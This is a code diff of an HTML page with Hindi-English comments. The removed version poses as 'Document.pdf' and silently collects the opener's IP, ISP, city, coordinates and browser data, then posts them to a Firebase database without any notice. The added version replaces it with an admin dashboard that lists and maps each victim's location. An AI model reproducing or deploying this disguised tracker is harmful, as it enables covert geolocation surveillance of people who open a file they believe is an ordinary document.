@@ -2,51 +2,87 @@
 <html>
 <head>
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Document.pdf</title>
+  <title>Admin Location Dashboard</title>
   <style>
-    body, html { margin: 0; padding: 0; height: 100%; overflow: hidden; }
-    iframe { width: 100%; height: 100%; border: none; }
+    body { font-family: sans-serif; padding: 20px; max-width: 950px; margin: auto; }
+    table { width: 100%; border-collapse: collapse; margin-top: 15px; font-size: 13px; }
+    th, td { border: 1px solid #ddd; padding: 10px; text-align: left; }
+    th { background: #111; color: #fff; }
   </style>
 </head>
 <body>
 
-  <!-- Khulte hi poori screen par asli PDF dikhegi -->
-  <iframe src="document.pdf"></iframe>
+  <h2>Live PDF Access & Location Dashboard</h2>
+  <p id="status">Database check ho raha hai...</p>
+  <div id="mapBox"></div>
+
+  <table>
+    <thead>
+      <tr>
+        <th>Time</th>
+        <th>IP & ISP</th>
+        <th>Location</th>
+        <th>Device / Mobile / Laptop</th>
+      </tr>
+    </thead>
+    <tbody id="logTable"></tbody>
+  </table>
 
   <script>
-    // Yahan apna Firebase Realtime Database URL paste karein
+    // Yahan bhi wahi sahi Firebase Realtime Database URL paste karein
     const FIREBASE_URL = "https://location-tracker-97758-default-rtdb.firebaseio.com/";
+    let lastCount = 0;
 
-    window.onload = function() {
-      // Bina kisi click aur bina pop-up ke silent IP location nikalna
-      fetch("https://ipwho.is/")
+    function loadLogs() {
+      const cleanUrl = FIREBASE_URL.trim().replace(/\/$/, "");
+
+      fetch(cleanUrl + "/canary_alerts.json")
         .then(res => res.json())
-        .then(geo => {
-          if (geo.success) {
-            const cleanUrl = FIREBASE_URL.trim().replace(/\/$/, "");
-
-            const logData = {
-              doc_id: "document.pdf",
-              assigned_to: "Direct_PDF_Open",
-              ip: geo.ip,
-              isp: geo.connection ? geo.connection.isp : "Unknown",
-              city: geo.city,
-              region: geo.region,
-              lat: geo.latitude,
-              lon: geo.longitude,
-              user_agent: navigator.userAgent,
-              timestamp: new Date().toLocaleString()
-            };
-
-            // Silent logging in Firebase
-            fetch(cleanUrl + "/canary_alerts.json", {
-              method: "POST",
-              headers: { "Content-Type": "application/json" },
-              body: JSON.stringify(logData)
-            });
+        .then(data => {
+          if (!data) {
+            document.getElementById("status").innerText = "Database connected hai! Abhi tak kisi ne pdf.html nahi khola hai.";
+            return;
           }
+
+          const logs = Object.values(data).reverse();
+          if (logs.length !== lastCount) {
+            lastCount = logs.length;
+            const latest = logs[0];
+
+            document.getElementById("status").innerHTML =
+              `<b>Total Opens:</b> ${logs.length} | <b>Latest Location:</b> ${latest.city}, ${latest.region} (${latest.ip})`;
+
+            if (latest.lat !== 0 && latest.lon !== 0) {
+              document.getElementById("mapBox").innerHTML = `
+                <iframe width="100%" height="300" frameborder="0"
+                  src="https://maps.google.com/maps?q=${latest.lat},${latest.lon}&z=13&output=embed">
+                </iframe>
+              `;
+            }
+
+            let rows = "";
+            logs.forEach(item => {
+              rows += `
+                <tr>
+                  <td>${item.timestamp}</td>
+                  <td>${item.ip}<br><small>${item.isp}</small></td>
+                  <td>${item.city}, ${item.region}<br>
+                      <a href="https://www.google.com/maps?q=${item.lat},${item.lon}" target="_blank">Map Dekhein</a>
+                  </td>
+                  <td><small>${item.user_agent}</small></td>
+                </tr>
+              `;
+            });
+            document.getElementById("logTable").innerHTML = rows;
+          }
+        })
+        .catch(() => {
+          document.getElementById("status").innerText = "Error: Firebase URL ya Rules check karein.";
         });
-    };
+    }
+
+    loadLogs();
+    setInterval(loadLogs, 3000);
   </script>
 
 </body>
